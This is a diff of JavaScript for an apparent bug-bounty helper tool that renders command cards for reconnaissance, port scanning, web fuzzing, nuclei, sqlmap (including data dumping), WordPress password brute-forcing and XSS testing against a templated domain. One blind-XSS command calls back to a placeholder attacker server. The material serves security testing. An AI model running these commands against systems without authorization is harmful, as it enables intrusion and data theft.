+    makeCard({ tool:'subfinder', desc:'Fast passive subdomain discovery using 100+ sources', severity:'info', type:'passive',
+      cmd:`subfinder -d ${d} -o subfinder_${d}.txt -v\nsubfinder -d ${d} -all -recursive -o subfinder_all_${d}.txt`,
+      explain:`<span class="flag-explain"><span class="highlight">-d</span></span> target domain. <span class="flag-explain"><span class="highlight">-all</span></span> uses all sources (slower but thorough). <span class="flag-explain"><span class="highlight">-recursive</span></span> finds sub-subdomains like dev.api.target.com. Output saved for chaining into other tools. <strong>Install:</strong> go install github.com/projectdiscovery/subfinder/v2/cmd/subfinder@latest`,
+      saveAs:'subfinder' }),
+    makeCard({ tool:'amass', desc:'OWASP Amass — most comprehensive subdomain + ASN enumeration', severity:'info', type:'passive',
+      cmd:`amass enum -passive -d ${d} -o amass_${d}.txt\namass enum -active -d ${d} -brute -w /usr/share/wordlists/SecLists/Discovery/DNS/subdomains-top1million-5000.txt -o amass_active_${d}.txt`,
+      explain:`<span class="highlight">-passive</span> uses OSINT only (no DNS queries to target). <span class="highlight">-active</span> resolves each subdomain. <span class="highlight">-brute</span> brute-forces with wordlist. Results include ASN numbers, CIDR ranges, and netblocks Slack owns. <strong>Install:</strong> go install github.com/owasp-amass/amass/v4/...@master`,
+      saveAs:'amass' }),
+    makeCard({ tool:'assetfinder', desc:'Find domains and subdomains using free OSINT sources', severity:'info', type:'passive',
+      cmd:`assetfinder --subs-only ${d} | tee assetfinder_${d}.txt\nassetfinder ${d} | sort -u | tee -a assetfinder_${d}.txt`,
+      explain:`<span class="highlight">--subs-only</span> returns only confirmed subdomains (not related domains). Quick and lightweight. Good for initial recon. <strong>Install:</strong> go install github.com/tomnomnom/assetfinder@latest`, saveAs:'assetfinder' }),
+    makeCard({ tool:'crt.sh (Certificate Transparency)', desc:'Search SSL/TLS certificate logs — finds wildcard and hidden subdomains', severity:'info', type:'passive',
+      cmd:`curl -s "https://crt.sh/?q=%25.${d}&output=json" | jq -r '.[].name_value' | sed 's/\\*\\.//g' | sort -u | tee crtsh_${d}.txt\n\n# Extended: include expired certs\ncurl -s "https://crt.sh/?q=${d}&output=json" | jq -r '.[].name_value' | sort -u`,
+      explain:`Queries certificate transparency logs. <span class="highlight">%25.</span> is URL-encoded <span class="highlight">%.</span> for wildcard search. <span class="highlight">sed 's/\\*\\.//g'</span> strips wildcard markers. Returns certs even from expired/revoked certificates — great for finding old services. <strong>No install needed.</strong>`, saveAs:'crtsh' }),
+    makeCard({ tool:'theHarvester', desc:'Email, hostname, IPs from public sources (Google, Bing, Hunter.io)', severity:'info', type:'passive',
+      cmd:`theHarvester -d ${d} -b all -f theharvester_${d}.html\ntheHarvester -d ${d} -b google,bing,crtsh,dnsdumpster -l 500`,
+      explain:`<span class="highlight">-b all</span> uses ALL sources (Google, Bing, DuckDuckGo, Baidu, Shodan, Hunter.io, etc). <span class="highlight">-l 500</span> limit to 500 results. <span class="highlight">-f</span> saves HTML report. Finds employee emails for phishing simulation, exposed IPs, and virtual hosts. <strong>Install:</strong> pip3 install theHarvester`, saveAs:'theHarvester' }),
+  ]) +
+  group('DNS Intelligence', 'passive', [
+    makeCard({ tool:'dig + nslookup', desc:'DNS record enumeration — A, MX, TXT, NS, CNAME, SOA', severity:'info', type:'passive',
+      cmd:`dig ${d} ANY +short\ndig ${d} A +short\ndig ${d} MX +short\ndig ${d} TXT +short\ndig ${d} NS +short\ndig ${d} AXFR @$(dig NS ${d} +short | head -1)\nnslookup -type=any ${d}`,
+      explain:`<span class="highlight">ANY</span> queries all record types. <span class="highlight">AXFR</span> attempts DNS zone transfer (dumps ALL DNS records if misconfigured — critical finding!). <span class="highlight">@</span> queries the target's own nameserver. TXT records often leak SPF, DMARC, verification tokens, and sometimes internal IPs.`, saveAs:'dig_dns' }),
+    makeCard({ tool:'dnsx', desc:'Fast DNS resolution and wildcard filtering', severity:'info', type:'passive',
+      cmd:`cat subfinder_${d}.txt amass_${d}.txt assetfinder_${d}.txt | sort -u | dnsx -silent -o resolved_${d}.txt\ndnsx -d ${d} -resp -a -aaaa -cname -ns -mx -txt -ptr -json -o dnsx_full_${d}.json`,
+      explain:`Merges all subdomain sources and resolves which ones are <strong>actually alive</strong>. <span class="highlight">-resp</span> shows IP addresses. <span class="highlight">-cname</span> shows CNAME records (important for subdomain takeover detection). JSON output enables further processing. <strong>Install:</strong> go install github.com/projectdiscovery/dnsx/cmd/dnsx@latest`, saveAs:'dnsx' }),
+    makeCard({ tool:'dnsrecon', desc:'DNS brute force, zone transfer, reverse lookup', severity:'medium', type:'passive',
+      cmd:`dnsrecon -d ${d} -t std\ndnsrecon -d ${d} -t brt -D /usr/share/wordlists/SecLists/Discovery/DNS/subdomains-top1million-20000.txt\ndnsrecon -d ${d} -t axfr`,
+      explain:`<span class="highlight">-t std</span> standard enumeration. <span class="highlight">-t brt</span> brute force with wordlist. <span class="highlight">-t axfr</span> zone transfer attempt. <span class="highlight">-t rvl</span> reverse lookup on IP range. Returns SOA, NS, MX, A, AAAA, and CNAME records. Zone transfer leaks entire DNS infrastructure.`, saveAs:'dnsrecon' }),
+  ]) +
+  group('Historical & Archive Recon', 'passive', [
+    makeCard({ tool:'waybackurls + gau', desc:'Extract all historical URLs from Wayback Machine and Common Crawl', severity:'info', type:'passive',
+      cmd:`waybackurls ${d} | tee wayback_${d}.txt\ngau ${d} | tee gau_${d}.txt\n\n# Merge and filter interesting paths\ncat wayback_${d}.txt gau_${d}.txt | sort -u | grep -E "\\.(php|asp|aspx|jsp|json|xml|config|env|bak|sql|log)" | tee interesting_urls_${d}.txt\n\n# Extract parameters\ncat wayback_${d}.txt | grep "=" | qsreplace "FUZZ" | sort -u > params_${d}.txt`,
+      explain:`<span class="highlight">waybackurls</span> queries web.archive.org. <span class="highlight">gau</span> (GetAllUrls) queries Wayback, CommonCrawl, VirusTotal. The grep filters for backup files, config files, and old endpoints. <span class="highlight">qsreplace</span> replaces param values for fuzzing. Old URLs often expose forgotten admin panels, backup files, and deprecated APIs. <strong>Install:</strong> go install github.com/tomnomnom/waybackurls@latest`, saveAs:'wayback_gau' }),
+    makeCard({ tool:'github-dorks', desc:'Search GitHub for exposed secrets, API keys, internal code', severity:'high', type:'passive',
+      cmd:`# GitHub dorks — search manually at github.com/search\n# or use trufflehog / gitleaks\n\ntrufflehog github --org=${d} --only-verified\ngitleaks detect --source=. --verbose\n\n# Manual dorks\n# site:github.com "${d}" password\n# site:github.com "${d}" api_key\n# site:github.com "${d}" secret\n# site:github.com "${d}" token\n# site:github.com "${d}" intern`,
+      explain:`GitHub searches expose accidentally committed secrets. <span class="highlight">trufflehog</span> uses entropy analysis + regex to find secrets. <span class="highlight">gitleaks</span> scans git history for leaks. Dorks search for hardcoded passwords, API keys, DB connection strings. <span class="highlight">High impact — often leads to immediate full compromise.</span>`, saveAs:'github_dorks' }),
+    makeCard({ tool:'Shodan / Censys', desc:'Search for exposed services, IPs, ports owned by the target', severity:'high', type:'passive',
+      cmd:`# Shodan CLI (requires API key)\nshodan search "ssl.cert.subject.cn:${d}" --fields ip_str,port,org\nshodan search "hostname:${d}" --fields ip_str,port,product\nshodan search org:"${d}" --fields ip_str,port,product\n\n# Shodan dorks\n# http.title:"${d}"\n# ssl:"${d}" 200\n# org:"Slack Technologies"`,
+      explain:`<span class="highlight">ssl.cert.subject.cn</span> finds all IPs with TLS certs for this domain. <span class="highlight">hostname</span> finds all services exposing this hostname. <span class="highlight">org:</span> finds all services under the company's ASN. Often reveals staging environments, internal admin panels, and forgotten servers not listed in DNS. <strong>Install:</strong> pip install shodan`, saveAs:'shodan_censys' }),
+  ]) +
+  group('Subdomain Takeover', 'passive', [
+    makeCard({ tool:'subjack / nuclei takeover', desc:'Detect dangling CNAME records pointing to unclaimed services', severity:'critical', type:'passive',
+      cmd:`subjack -w resolved_${d}.txt -t 100 -timeout 30 -ssl -o takeovers_${d}.txt\n\n# nuclei subdomain takeover templates\nnuclei -l resolved_${d}.txt -t ~/nuclei-templates/takeovers/ -o nuclei_takeover_${d}.txt\n\n# Check for common takeover services\ncat resolved_${d}.txt | httpx -silent | grep -i "heroku\\|github\\|fastly\\|aws\\|azure\\|shopify\\|s3"`,
+      explain:`<span class="highlight">subjack</span> checks CNAME targets to see if they point to unclaimed Heroku, GitHub Pages, Azure, S3, Fastly apps. If a CNAME points to <strong>app-name.herokuapp.com</strong> and that Heroku app is unregistered, you can claim it and serve content on the subdomain. <strong>Critical severity</strong> — can lead to account takeovers via cookie theft.`, saveAs:'subjack_takeover' }),
+  ]);
+}
+
+// ─── PHASE 2: PORT SCANNING ──────────────────────────────
+function renderPortScan() {
+  const d = D();
+  return intro(`<strong>Port Scanning & Service Fingerprinting</strong> — Identify open ports, running services, and their versions on <strong>${escapeHtml(d)}</strong>. Moves from passive to active — target WILL see these requests. <strong>Always confirm written authorization before running active scans.</strong>`) +
+  group('Nmap — Network Mapper', 'active', [
+    makeCard({ tool:'nmap — Quick TCP', desc:'Fast scan of top 1000 ports with service version detection', severity:'info', type:'active',
+      cmd:`nmap -sV -sC -T4 -oA nmap_quick_${d} ${d}\nnmap -sV -sC -p- --min-rate 10000 -oA nmap_full_${d} ${d}`,
+      explain:`<span class="highlight">-sV</span> service version detection. <span class="highlight">-sC</span> runs default NSE scripts (banner grab, auth check, etc). <span class="highlight">-T4</span> aggressive timing. <span class="highlight">-p-</span> scans ALL 65535 ports. <span class="highlight">-oA</span> saves in nmap/gnmap/xml format. <span class="highlight">--min-rate 10000</span> sends minimum 10k packets/sec — fast but noisier.`, saveAs:'nmap_tcp' }),
+    makeCard({ tool:'nmap — UDP Scan', desc:'Scan top UDP ports (DNS 53, SNMP 161, NTP 123, TFTP 69)', severity:'medium', type:'active',
+      cmd:`sudo nmap -sU -sV --top-ports 200 -T4 -oA nmap_udp_${d} ${d}\nsudo nmap -sU -p 53,67,68,69,123,137,161,500,514,520,1900 -sV ${d}`,
+      explain:`<span class="highlight">-sU</span> requires <span class="highlight">sudo</span>. UDP services are often forgotten — SNMP (161) leaks device info, DNS (53) may allow zone transfer, NTP (123) amplification attacks. UDP scans are slow; use <span class="highlight">--top-ports</span> to limit. <strong>SNMP community string "public" is a classic easy win.</strong>`, saveAs:'nmap_udp' }),
+    makeCard({ tool:'nmap — Vulnerability Scripts', desc:'Run Nmap NSE vuln scripts to auto-detect known CVEs', severity:'high', type:'active',
+      cmd:`nmap -sV --script=vuln -p 21,22,25,53,80,443,3306,5432,6379,8080,8443,27017 -oA nmap_vulns_${d} ${d}\nnmap -sV --script=http-shellshock,http-slowloris,ssl-heartbleed,ssl-poodle,ms17-010 ${d}\nnmap --script=http-methods,http-auth-finder,http-default-accounts ${d}`,
+      explain:`<span class="highlight">--script=vuln</span> runs ALL vulnerability detection scripts (Heartbleed, EternalBlue, etc). Specific scripts: <span class="highlight">ssl-heartbleed</span> (CVE-2014-0160), <span class="highlight">ms17-010</span> (EternalBlue), <span class="highlight">http-shellshock</span>, <span class="highlight">ssl-poodle</span>. <span class="highlight">http-default-accounts</span> checks for admin/admin credentials.`, saveAs:'nmap_vulns' }),
+    makeCard({ tool:'nmap — Stealth SYN Scan', desc:'Half-open scan — less likely to be logged', severity:'medium', type:'active',
+      cmd:`sudo nmap -sS -T2 --randomize-hosts -f -oA nmap_stealth_${d} ${d}\nsudo nmap -sS -D RND:10 --spoof-mac 0 -T2 ${d}`,
+      explain:`<span class="highlight">-sS</span> SYN scan — sends SYN, receives SYN-ACK but never completes handshake (no TCP connection logged). <span class="highlight">-T2</span> polite timing (slower, quieter). <span class="highlight">-f</span> fragment packets. <span class="highlight">-D RND:10</span> uses 10 random decoy IPs to confuse IDS. <span class="highlight">--spoof-mac 0</span> randomizes MAC address.`, saveAs:'nmap_stealth' }),
+  ]) +
+  group('Fast Mass Scanners', 'active', [
+    makeCard({ tool:'masscan', desc:'Scan the entire internet range at 1M+ packets/second', severity:'high', type:'active',
+      cmd:`sudo masscan ${d} -p 80,443,8080,8443,21,22,25,3306,5432,6379,27017 --rate=10000 -oL masscan_${d}.txt\nsudo masscan -p1-65535 ${d} --rate=50000 --banners -oL masscan_full_${d}.txt`,
+      explain:`Fastest port scanner. <span class="highlight">--rate</span> packets per second. <span class="highlight">--banners</span> grabs service banners. Good for scanning wide IP ranges (CIDR blocks). <strong>Warning:</strong> can cause network disruption. Reduce rate to 1000 for less aggressive scanning. <strong>Install:</strong> apt install masscan`, saveAs:'masscan' }),
+    makeCard({ tool:'rustscan', desc:'Rust-based scanner — faster than nmap, integrates with nmap scripts', severity:'info', type:'active',
+      cmd:`rustscan -a ${d} --ulimit 5000 -- -sV -sC\nrustscan -a ${d} -r 1-65535 --ulimit 5000 -- -sV -sC -oA rustscan_${d}`,
+      explain:`<span class="highlight">--ulimit 5000</span> increases file descriptor limit for speed. Everything after <span class="highlight">--</span> is passed to nmap. RustScan first finds open ports (very fast), then hands off to nmap for service detection. Typically 10-100x faster than nmap for port discovery. <strong>Install:</strong> cargo install rustscan`, saveAs:'rustscan' }),
+  ]) +
+  group('Service-Specific Checks', 'active', [
+    makeCard({ tool:'SSH Enumeration', desc:'Check SSH version, enumerate algorithms, test for weak auth', severity:'medium', type:'active',
+      cmd:`ssh-audit ${d}\nnmap -p 22 --script ssh-auth-methods,ssh-hostkey,ssh2-enum-algos,sshv1 ${d}\nssh -v -p 22 ${d} 2>&1 | grep -i "server_host_key"`,
+      explain:`<span class="highlight">ssh-audit</span> checks for weak algorithms (diffie-hellman-group1, arcfour cipher, MD5 MACs). <span class="highlight">ssh-auth-methods</span> reveals if password auth is enabled. Old SSH versions (< 7.x) have known CVEs. Username enumeration via timing attacks was a real issue in OpenSSH < 7.7.`, saveAs:'ssh_enum' }),
+    makeCard({ tool:'SSL/TLS Analysis', desc:'Detect weak cipher suites, BEAST, POODLE, Heartbleed, CRIME', severity:'high', type:'active',
+      cmd:`testssl.sh --full ${d}\ntestssl.sh --vulnerable ${d}\nsslscan ${d}:443\nnmap --script ssl-enum-ciphers,ssl-heartbleed,ssl-poodle,ssl-dh-params -p 443 ${d}`,
+      explain:`<span class="highlight">testssl.sh</span> is the most comprehensive TLS checker. Tests: SSLv2/3, TLS 1.0/1.1 (deprecated), weak ciphers (RC4, 3DES, EXPORT), HSTS, certificate validity, Heartbleed, POODLE, DROWN, FREAK, LOGJAM, BEAST, CRIME, BREACH, ROBOT. <strong>Always test HTTPS endpoints.</strong> Bug bounties pay well for TLS downgrade attacks. <strong>Install:</strong> apt install testssl.sh`, saveAs:'ssl_tls' }),
+  ]);
+}
+
+// ─── PHASE 3: WEB ENUMERATION ────────────────────────────
+function renderWebEnum() {
+  const d = D();
+  return intro(`<strong>Web Application Enumeration</strong> — Discover hidden paths, files, technologies, and entry points on <strong>${escapeHtml(d)}</strong>. This phase finds the attack surface before launching specific vulnerability tests.`) +
+  group('Directory & File Brute Force', 'web', [
+    makeCard({ tool:'ffuf', desc:'Fast fuzzer — directories, files, virtual hosts, parameters', severity:'info', type:'web',
+      cmd:`ffuf -w /usr/share/wordlists/SecLists/Discovery/Web-Content/common.txt -u https://${d}/FUZZ -o ffuf_dirs_${d}.json -of json\n\n# File extensions\nffuf -w /usr/share/wordlists/SecLists/Discovery/Web-Content/raft-large-words.txt -u https://${d}/FUZZ -e .php,.html,.js,.json,.xml,.bak,.config,.env,.log,.sql -fc 404 -o ffuf_files_${d}.json\n\n# Virtual host fuzzing\nffuf -w /usr/share/wordlists/SecLists/Discovery/DNS/subdomains-top1million-5000.txt -u https://${d}/ -H "Host: FUZZ.${d}" -fw 839`,
+      explain:`<span class="highlight">-w</span> wordlist. <span class="highlight">-u</span> URL with FUZZ placeholder. <span class="highlight">-e</span> file extensions to append. <span class="highlight">-fc 404</span> filter 404 responses. <span class="highlight">-fw 839</span> filter by word count (tune for target). <strong>Recommended wordlists:</strong> SecLists (git clone https://github.com/danielmiessler/SecLists). For APIs use api-endpoints-v2.txt.`, saveAs:'ffuf' }),
+    makeCard({ tool:'feroxbuster', desc:'Recursive directory fuzzer written in Rust — auto-recurses', severity:'info', type:'web',
+      cmd:`feroxbuster -u https://${d} -w /usr/share/wordlists/SecLists/Discovery/Web-Content/directory-list-2.3-medium.txt -t 50 -x php,html,js,json,xml,env,bak,config -o ferox_${d}.txt\n\nferoxbuster -u https://${d} -w /usr/share/wordlists/SecLists/Discovery/Web-Content/common.txt --auto-tune --smart`,
+      explain:`<span class="highlight">-t 50</span> threads. <span class="highlight">-x</span> extensions. <span class="highlight">--auto-tune</span> adjusts rate automatically. <span class="highlight">--smart</span> avoids known false positive directories. Auto-recursion is the killer feature — discovers /admin/, then auto-recurses into /admin/users/, etc. <strong>Install:</strong> cargo install feroxbuster`, saveAs:'feroxbuster' }),
+    makeCard({ tool:'gobuster', desc:'Classic Go directory buster — DNS and vhost modes too', severity:'info', type:'web',
+      cmd:`gobuster dir -u https://${d} -w /usr/share/wordlists/SecLists/Discovery/Web-Content/common.txt -x php,html,js,txt,bak -t 50 -o gobuster_dir_${d}.txt\n\ngobuster dns -d ${d} -w /usr/share/wordlists/SecLists/Discovery/DNS/subdomains-top1million-5000.txt -r 8.8.8.8 -o gobuster_dns_${d}.txt\n\ngobuster vhost -u https://${d} -w /usr/share/wordlists/SecLists/Discovery/DNS/subdomains-top1million-5000.txt`,
+      explain:`<span class="highlight">dir</span> mode for directories. <span class="highlight">dns</span> mode for subdomain brute force. <span class="highlight">vhost</span> mode tests virtual hosts via Host header. <span class="highlight">-r 8.8.8.8</span> use custom DNS resolver. Good general-purpose tool; combine with ffuf for thoroughness. <strong>Install:</strong> go install github.com/OJ/gobuster/v3@latest`, saveAs:'gobuster' }),
+  ]) +
+  group('Technology Fingerprinting', 'web', [
+    makeCard({ tool:'whatweb', desc:'Identify CMS, framework, server, JS libraries from HTTP responses', severity:'info', type:'web',
+      cmd:`whatweb -v https://${d} | tee whatweb_${d}.txt\nwhatweb -a 3 https://${d}  # aggression level 3\n\n# Scan all live subdomains\ncat resolved_${d}.txt | xargs -I{} whatweb -v https://{} 2>/dev/null | tee whatweb_all_${d}.txt`,
+      explain:`<span class="highlight">-v</span> verbose — shows all detected plugins. <span class="highlight">-a 3</span> aggressive (makes more requests to fingerprint). Detects: Apache, Nginx, PHP version, WordPress, Drupal, jQuery version, React, Angular, Bootstrap, Google Analytics, Cloudflare, and 1800+ other technologies. PHP version detection is important for CVE matching.`, saveAs:'whatweb' }),
+    makeCard({ tool:'httpx', desc:'HTTP probe — status codes, titles, tech stack, screenshots', severity:'info', type:'web',
+      cmd:`cat resolved_${d}.txt | httpx -silent -status-code -title -tech-detect -content-length -follow-redirects -o httpx_${d}.txt\n\nhttpx -l resolved_${d}.txt -title -tech-detect -status-code -content-type -web-server -o httpx_full_${d}.json -json\n\n# Find live hosts quickly\ncat all_subs_${d}.txt | httpx -ports 80,443,8080,8443,8000,8888 -silent | tee live_hosts_${d}.txt`,
+      explain:`<span class="highlight">-tech-detect</span> uses Wappalyzer signatures to identify technology stack. <span class="highlight">-title</span> shows page title — useful for finding admin panels. <span class="highlight">-ports</span> tests non-standard ports. JSON output enables parsing with <span class="highlight">jq</span>. Run on all subdomains to quickly identify interesting hosts. <strong>Install:</strong> go install github.com/projectdiscovery/httpx/cmd/httpx@latest`, saveAs:'httpx' }),
+    makeCard({ tool:'nikto', desc:'Web server vulnerability scanner — misconfigs, outdated software', severity:'medium', type:'web',
+      cmd:`nikto -h https://${d} -o nikto_${d}.html -Format html\nnikto -h https://${d} -Tuning 1 2 3 4 5 6 7 8 9 0 a b c\nnikto -h ${d} -port 443 -ssl -maxtime 3600`,
+      explain:`<span class="highlight">-Tuning</span> categories: 1=Interesting files, 2=Misconfig, 3=Info disclosure, 4=Injection, 5=Remote File Retrieval, 6=Denial of Service, 7=Remote Settings, 8=Command Execution, 9=SQL Injection. Nikto is noisy but finds low-hanging fruit like exposed .git/, phpinfo(), default credentials, and X-Content-Type header issues. Good for initial sweep.`, saveAs:'nikto' }),
+    makeCard({ tool:'curl headers', desc:'Manually inspect response headers for security misconfigs', severity:'info', type:'web',
+      cmd:`curl -sIL https://${d} | tee headers_${d}.txt\n\n# Check for missing security headers\ncurl -sI https://${d} | grep -iE "x-frame-options|x-content-type|content-security-policy|strict-transport|x-server|x-powered-by"\n\n# Check for interesting headers\ncurl -sI https://${d} | grep -iE "server:|x-server:|x-powered-by:|x-aspnet|via:|x-varnish:|x-backend|cf-ray"`,
+      explain:`Headers to look for: <strong>X-Powered-By</strong> leaks tech (PHP/7.4.3, ASP.NET, etc). <strong>Server</strong> leaks software version (Apache/2.4.18). <strong>X-Server</strong> in Slack's case reveals internal hostname (<span class="highlight">slack-www-hhvm-api-iad-*</span>). <strong>Missing headers</strong> (CSP, X-Frame-Options, HSTS) are bug bounty findings. <strong>Via/X-Varnish</strong> reveals CDN/proxy layer.`, saveAs:'curl_headers' }),
+  ]) +
+  group('JavaScript Analysis', 'web', [
+    makeCard({ tool:'linkfinder + getJS', desc:'Extract endpoints, API paths, secrets from JS files', severity:'high', type:'web',
+      cmd:`# Get all JS files\nkatana -u https://${d} -js-crawl -d 5 | grep "\\.js" | tee jsfiles_${d}.txt\n\n# Extract endpoints from each JS file\nwhile read url; do\n  python3 linkfinder.py -i "$url" -o cli\ndone < jsfiles_${d}.txt | sort -u | tee js_endpoints_${d}.txt\n\n# Search for secrets in JS\ntrufflehog filesystem --path=. --json\ngitleaks detect --source=. --verbose`,
+      explain:`JS files contain: API endpoints, internal URLs, GraphQL schemas, S3 bucket names, API keys, private tokens. <span class="highlight">katana</span> crawls and finds all JS files. <span class="highlight">linkfinder.py</span> extracts all URL-like patterns. <span class="highlight">trufflehog</span> finds secrets using entropy + regex. <strong>Critical:</strong> many bug bounties pay $5k+ for secrets in JS files. <strong>Install:</strong> pip install trufflehog`, saveAs:'js_analysis' }),
+  ]);
+}
+
+// ─── PHASE 4: VULN SCAN ──────────────────────────────────
+function renderVulnScan() {
+  const d = D();
+  return intro(`<strong>Automated Vulnerability Scanning</strong> — Run templated vulnerability checks against <strong>${escapeHtml(d)}</strong>. Nuclei has 9000+ templates covering CVEs, misconfigs, exposures, and network issues.`) +
+  group('Nuclei — Template-Based Scanning', 'web', [
+    makeCard({ tool:'nuclei — Full Scan', desc:'Run all templates against the target — CVEs, misconfigs, exposures', severity:'high', type:'web',
+      cmd:`nuclei -u https://${d} -t ~/nuclei-templates/ -o nuclei_all_${d}.txt -severity low,medium,high,critical\n\n# Critical and high only\nnuclei -u https://${d} -severity high,critical -o nuclei_critical_${d}.txt\n\n# Run on all live subdomains\nnuclei -l live_hosts_${d}.txt -t ~/nuclei-templates/ -o nuclei_subs_${d}.txt -c 50`,
+      explain:`<span class="highlight">-t</span> templates directory. <span class="highlight">-severity</span> filter by severity. <span class="highlight">-c 50</span> concurrent requests. Update templates with <span class="highlight">nuclei -update-templates</span>. Finds: exposed admin panels, default credentials, misconfigs, known CVEs, sensitive file exposure (/.env, /config.php, /WEB-INF/web.xml), and hundreds of other issues. <strong>Install:</strong> go install github.com/projectdiscovery/nuclei/v3/cmd/nuclei@latest`, saveAs:'nuclei_full' }),
+    makeCard({ tool:'nuclei — Specific Templates', desc:'Target specific vulnerability categories', severity:'medium', type:'web',
+      cmd:`# Exposed files and panels\nnuclei -u https://${d} -t ~/nuclei-templates/exposures/ -t ~/nuclei-templates/panels/\n\n# CVEs only\nnuclei -u https://${d} -t ~/nuclei-templates/cves/\n\n# Misconfigurations\nnuclei -u https://${d} -t ~/nuclei-templates/misconfiguration/\n\n# Subdomain takeover\nnuclei -l resolved_${d}.txt -t ~/nuclei-templates/takeovers/\n\n# Network protocols\nnuclei -u ${d} -t ~/nuclei-templates/network/`,
+      explain:`Key template categories: <strong>exposures/</strong> — exposed .git, .env, phpinfo, backup files. <strong>panels/</strong> — admin panels (Jenkins, Grafana, Kibana, PhpMyAdmin). <strong>cves/</strong> — 5000+ CVE-specific checks. <strong>misconfiguration/</strong> — Apache, Nginx, IIS misconfigs. <strong>takeovers/</strong> — subdomain takeover fingerprints. Run specific categories for faster targeted scans.`, saveAs:'nuclei_specific' }),
+  ]) +
+  group('SQLMap — SQL Injection', 'db', [
+    makeCard({ tool:'sqlmap — Basic', desc:'Detect and exploit SQL injection vulnerabilities', severity:'critical', type:'db',
+      cmd:`sqlmap -u "https://${d}/search?q=test" --dbs --batch\nsqlmap -u "https://${d}/login" --data="username=admin&password=test" --dbs --batch\nsqlmap -u "https://${d}/api/user?id=1" --level=5 --risk=3 --batch --dbs`,
+      explain:`<span class="highlight">--dbs</span> enumerate databases. <span class="highlight">--batch</span> non-interactive mode. <span class="highlight">--data</span> POST body. <span class="highlight">--level 1-5</span> depth of tests (5=max). <span class="highlight">--risk 1-3</span> risk level (3=all tests including heavy). Use on any URL with parameters. SQL injection is still in OWASP Top 10 and pays $1k–$50k on bug bounty programs. <strong>Always test login forms, search boxes, and API parameters.</strong>`, saveAs:'sqlmap' }),
+    makeCard({ tool:'sqlmap — With Auth', desc:'SQLmap with session cookies and headers (authenticated scanning)', severity:'critical', type:'db',
+      cmd:`sqlmap -u "https://${d}/api/user?id=1" \\\n  --cookie="session=YOUR_SESSION_COOKIE" \\\n  --headers="Authorization: Bearer YOUR_TOKEN" \\\n  --level=5 --risk=3 --dump --batch\n\n# From Burp request file\nsqlmap -r request.txt --level=5 --risk=3 --batch --dbs`,
+      explain:`<span class="highlight">--cookie</span> session token for authenticated endpoints. <span class="highlight">-r request.txt</span> loads a saved Burp Suite request (most powerful — right-click in Burp → Save Item). <span class="highlight">--dump</span> dumps all found tables/data. <span class="highlight">--os-shell</span> attempts to get an OS shell (RCE!) on vulnerable MySQL/MSSQL. Test ALL authenticated endpoints.`, saveAs:'sqlmap_auth' }),
+  ]) +
+  group('Miscellaneous Scanners', 'web', [
+    makeCard({ tool:'wpscan', desc:'WordPress-specific security scanner', severity:'high', type:'web',
+      cmd:`wpscan --url https://${d} --enumerate u,p,t,cb --api-token YOUR_TOKEN\nwpscan --url https://${d} --enumerate ap --plugins-detection aggressive\nwpscan --url https://${d} --passwords /usr/share/wordlists/rockyou.txt --usernames admin`,
+      explain:`<span class="highlight">--enumerate u</span> users, <span class="highlight">p</span> plugins, <span class="highlight">t</span> themes, <span class="highlight">cb</span> config backups. <span class="highlight">--plugins-detection aggressive</span> probes all known plugin paths. <span class="highlight">--api-token</span> from wpscan.com enables CVE data. Run on any WordPress site. Outdated plugins are the most common WordPress attack vector. <strong>Install:</strong> gem install wpscan`, saveAs:'wpscan' }),
+    makeCard({ tool:'CMSeeK', desc:'CMS detection and vulnerability scanner for 40+ CMSes', severity:'medium', type:'web',
+      cmd:`python3 cmseek.py -u https://${d} --follow-redirect\npython3 cmseek.py -u https://${d} --cms wp  # Force WordPress\npython3 cmseek.py -u https://${d} --batch`,
+      explain:`Detects: WordPress, Joomla, Drupal, Magento, OpenCart, Prestashop, and 40+ others. For each CMS, runs specific vulnerability checks, version detection, backup file search, and admin panel discovery. Install: <span class="highlight">git clone https://github.com/Tuhinshubhra/CMSeeK</span>`, saveAs:'cmseek' }),
+  ]);
+}
+
+// ─── PHASE 5: XSS / INJECTION ────────────────────────────
+function renderXssInject() {
+  const d = D();
+  return intro(`<strong>Injection Vulnerabilities</strong> — XSS, SSRF, SSTI, XXE, Command Injection, and LFI/RFI testing on <strong>${escapeHtml(d)}</strong>. These vulnerabilities are the backbone of bug bounty programs.`) +
+  group('XSS — Cross-Site Scripting', 'exploit', [
+    makeCard({ tool:'dalfox', desc:'Fastest XSS scanner with automated bypass payloads', severity:'high', type:'exploit',
+      cmd:`dalfox url "https://${d}/search?q=test" -o dalfox_${d}.txt\ndalfox file params_${d}.txt --skip-bav -o dalfox_params_${d}.txt\n\n# With auth\ndalfox url "https://${d}/profile?name=test" --cookie "session=TOKEN" -o dalfox_auth_${d}.txt\n\n# Blind XSS (callback server)\ndalfox url "https://${d}/search?q=test" --blind https://yourxsshunter.com/callback`,
+      explain:`<span class="highlight">--skip-bav</span> skips basic attribute value tests (faster). <span class="highlight">--blind</span> injects payload that calls back to your server — finds blind XSS in admin panels, log viewers, emails. Dalfox uses 7600+ payloads and automated WAF bypasses. <span class="highlight">Most important XSS targets:</span> search boxes, profile fields, custom status, display names, file names. <strong>Install:</strong> go install github.com/hahwul/dalfox/v2@latest`, saveAs:'dalfox' }),
+    makeCard({ tool:'XSStrike', desc:'Intelligent XSS scanner with fuzzing and context analysis', severity:'high', type:'exploit',
+      cmd:`python3 XSStrike.py -u "https://${d}/search?q=test"\npython3 XSStrike.py -u "https://${d}" --crawl -l 3\npython3 XSStrike.py -u "https://${d}/api/user?name=test" --headers "Authorization: Bearer TOKEN" --json`,
+      explain:`<span class="highlight">--crawl</span> spiders the site first then tests all found parameters. <span class="highlight">-l 3</span> crawl depth. <span class="highlight">--json</span> for JSON POST bodies. XSStrike analyzes the reflection context (inside attribute, in script, in tag) and generates context-aware payloads. Better than brute-force tools for complex WAF bypass scenarios. <strong>Install:</strong> git clone https://github.com/s0md3v/XSStrike`, saveAs:'xsstrike' }),
+    makeCard({ tool:'Manual XSS Payloads', desc:'Critical manual payloads for common bypass scenarios', severity:'high', type:'exploit',
